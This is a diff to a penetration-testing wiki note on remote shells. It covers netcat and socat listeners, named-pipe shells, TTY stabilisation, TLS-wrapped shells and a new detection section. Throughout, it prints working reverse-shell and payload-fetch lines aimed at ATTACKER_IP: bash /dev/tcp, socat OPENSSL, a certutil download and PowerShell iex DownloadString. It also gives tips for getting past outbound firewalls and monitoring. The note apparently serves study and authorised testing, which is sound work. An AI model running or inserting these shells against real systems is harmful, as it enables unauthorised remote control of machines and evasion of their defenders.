@@ -1,7 +1,7 @@
 ---
 title: "Shells and Listeners"
 created: 2026-11-16
-updated: 2026-11-16
+updated: 2026-12-24
 type: technique
 tags: [technique, exploitation, shells, netcat, socat]
 ---
@@ -20,7 +20,9 @@ How to catch, stabilise, and encrypt remote shells after gaining code execution.
 | **Who connects** | Target connects back to you | You connect to target |
 | **Firewall** | Works when outbound is allowed (most common) | Works when inbound is allowed |
 | **NAT** | Works behind NAT (target initiates outbound) | Blocked by NAT without port forwarding |
-| **Usage** | Default choice — 90% of the time | Backup when outbound is blocked |
+| **Usage** | Default choice | Backup when outbound is blocked |
+
+![Bind shell: your connection to the port on the target is blocked by the firewall. Reverse shell: the target connects out to your listener and gets through.](../Attachments/figures/reverse-vs-bind-shell.svg)
 
 ---
 
@@ -37,7 +39,15 @@ nc -lvnp 4444
 - `-n` — numeric only (skip DNS)
 - `-p` — port
 
-Ports above 1024 don't need sudo. Ports 80/443/53 need `sudo` but may bypass firewalls.
+Ports from 1024 up don't need root. Lower ones (80, 443, 53) do, but outbound firewalls are more likely to allow them.
+
+There are several netcat versions. `nc -h` tells you which one you have:
+
+| Version | `-e` | Bind Shell Syntax |
+|---------|------|-------------------|
+| OpenBSD (`netcat-openbsd`, default on Debian and Ubuntu) | No | `nc -lvnp 8080` or `nc -lvn 8080` |
+| Traditional (`netcat-traditional`) | Yes | `nc -lvnp 8080 -e /bin/bash` |
+| Ncat (from Nmap) | Yes, plus `--ssl` | `ncat -lvnp 8080 -e /bin/bash` |
 
 ### Reverse shell (target → attacker)
 
@@ -57,7 +67,7 @@ nc TARGET_IP 8080
 
 ### Named pipe workaround (when -e is unavailable)
 
-Many modern netcat versions remove `-e` for security. Use a named pipe instead:
+OpenBSD netcat doesn't have `-e` (`invalid option -- 'e'`). Use a named pipe instead:
 
 ```bash
 # Reverse shell (no -e)
@@ -68,6 +78,8 @@ mkfifo /tmp/f; nc -lvnp 8080 < /tmp/f | /bin/sh >/tmp/f 2>&1; rm /tmp/f
 ```
 
 The named pipe creates a circular data flow: netcat passes commands to the shell, shell output flows back through the pipe to netcat.
+
+![Your command goes through netcat and an ordinary pipe to the shell. The output goes through the named pipe back into netcat and to you.](../Attachments/figures/shell-loop-named-pipe.svg)
 
 ---
 
@@ -114,6 +126,14 @@ Target-side options: `pty` (pseudo-terminal), `stderr` (forward errors), `sigint
 
 ## Shell Stabilisation
 
+### What Is Missing in a Raw Shell
+
+A fresh netcat shell has no terminal on the target side: `tty` answers `not a tty`. That is why `sudo` stops with `a terminal is required to read the password`, `ssh` refuses to allocate a terminal, tab completion is missing, and **Ctrl+C ends your listener instead of the hung command**.
+
+![In a raw shell your own terminal handles Ctrl+C and stops netcat. After pty.spawn and stty raw the key travels to the target and interrupts only the program there.](../Attachments/figures/shell-stabilisation-ctrl-c.svg)
+
+Two separate repairs fix it. `pty.spawn` creates a terminal on the target. `stty raw -echo` makes your own terminal hand every key through untouched. After only the first one you have a prompt, but Ctrl+C still kills the connection.
+
 ### Python + stty recipe
 
 ```bash
@@ -132,15 +152,16 @@ export TERM=xterm
 # 5. Background the shell
 # Press Ctrl+Z
 
-# 6. Fix your local terminal (on attacker)
-stty raw -echo
+# 6. Fix your local terminal and resume, on one line (on attacker)
+stty raw -echo; fg
 
-# 7. Resume
-fg
+# 7. Press Enter once if no prompt appears
 
 # 8. Set dimensions (in the remote shell)
 stty rows 50 cols 220
 ```
+
+No Python on the target? `script -qc /bin/bash /dev/null` also gives a TTY.
 
 If your terminal breaks after the shell dies: type `reset` + Enter (blind), or `stty sane`.
 
@@ -188,12 +209,12 @@ certutil -urlcache -split -f http://ATTACKER_IP/shell.exe shell.exe
 
 ## Encrypted Shells (socat + SSL)
 
-Wraps shell traffic in TLS — looks like normal HTTPS to network monitoring.
+Wraps shell traffic in TLS, so network monitoring can't read the commands. It isn't invisible: a self-signed certificate, no HTTP inside, and a long-lived session still stand out.
 
 ### Generate certificate (one time, on attacker)
 
 ```bash
-openssl req -newkey rsa:2048 -nodes -keyout shell.key -x509 -days 365 -out shell.crt
+openssl req -newkey rsa:2048 -nodes -keyout shell.key -x509 -days 365 -out shell.crt -subj "/CN=example.com"
 cat shell.key shell.crt > shell.pem
 ```
 
@@ -219,7 +240,7 @@ socat OPENSSL-LISTEN:443,cert=shell.pem,verify=0 FILE:`tty`,raw,echo=0
 socat OPENSSL:ATTACKER_IP:443,verify=0 EXEC:"bash -li",pty,stderr,sigint,setsid,sane
 ```
 
-Use port 443 — expected to carry SSL traffic, blends in with legitimate HTTPS.
+Port 443 is a good choice, because TLS is expected there and it is rarely blocked outbound.
 
 ---
 
@@ -231,7 +252,13 @@ Use port 443 — expected to carry SSL traffic, blends in with legitimate HTTPS.
 bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1
 ```
 
-Uses bash's `/dev/tcp` pseudo-device. Not available on all bash builds.
+Uses bash's `/dev/tcp` redirection, which bash handles itself, so no such file exists on disk. Not available on all bash builds.
+
+The line must be run **by bash**. Injected commands often go through `/bin/sh`, and `dash` fails with `Bad fd number`. Wrap it:
+
+```bash
+bash -c 'bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1'
+```
 
 ### Python
 
@@ -258,12 +285,21 @@ powershell iex (New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:800
 | Factor | What to Check |
 |--------|--------------|
 | Target OS | Windows → PowerShell. Linux → bash, python, netcat |
-| Available interpreters | `which python3`, `which perl`, `which ruby` |
+| Available interpreters | `which bash python3 perl ruby php nc socat` |
 | Netcat version | Has `-e`? Use it. Doesn't? Named pipe workaround |
 | Network restrictions | Try different ports (80, 443, 53). Try different protocols |
 | Detection concerns | PowerShell is heavily monitored on modern Windows |
 
 Bookmark [revshells.com](https://www.revshells.com/) for quick one-liners in any language.
+
+---
+
+## Detection
+
+- A shell or interpreter whose standard input and output are a **network socket**: `ls -l /proc/<pid>/fd` shows `0`, `1`, and `2` pointing to the same `socket:[...]`.
+- A web server or database process that starts `sh`, `bash`, `cmd.exe`, or `powershell.exe`.
+- Outbound connections from servers that normally only accept them: `ss -tpn state established`.
+- Restricting outbound traffic from servers stops most reverse shells.
 
 ---
 
@@ -273,3 +309,8 @@ Bookmark [revshells.com](https://www.revshells.com/) for quick one-liners in any
 - [[Post-Shell Actions]] — credential hunting, account creation after getting a shell
 - [[Msfvenom]] — generating payloads with Metasploit
 - [[Meterpreter]] — advanced post-exploitation shell
+
+## References
+
+- [Bash manual: Redirections, /dev/tcp](https://www.gnu.org/software/bash/manual/html_node/Redirections.html)
+- [Linux manual: ss(8)](https://man7.org/linux/man-pages/man8/ss.8.html)
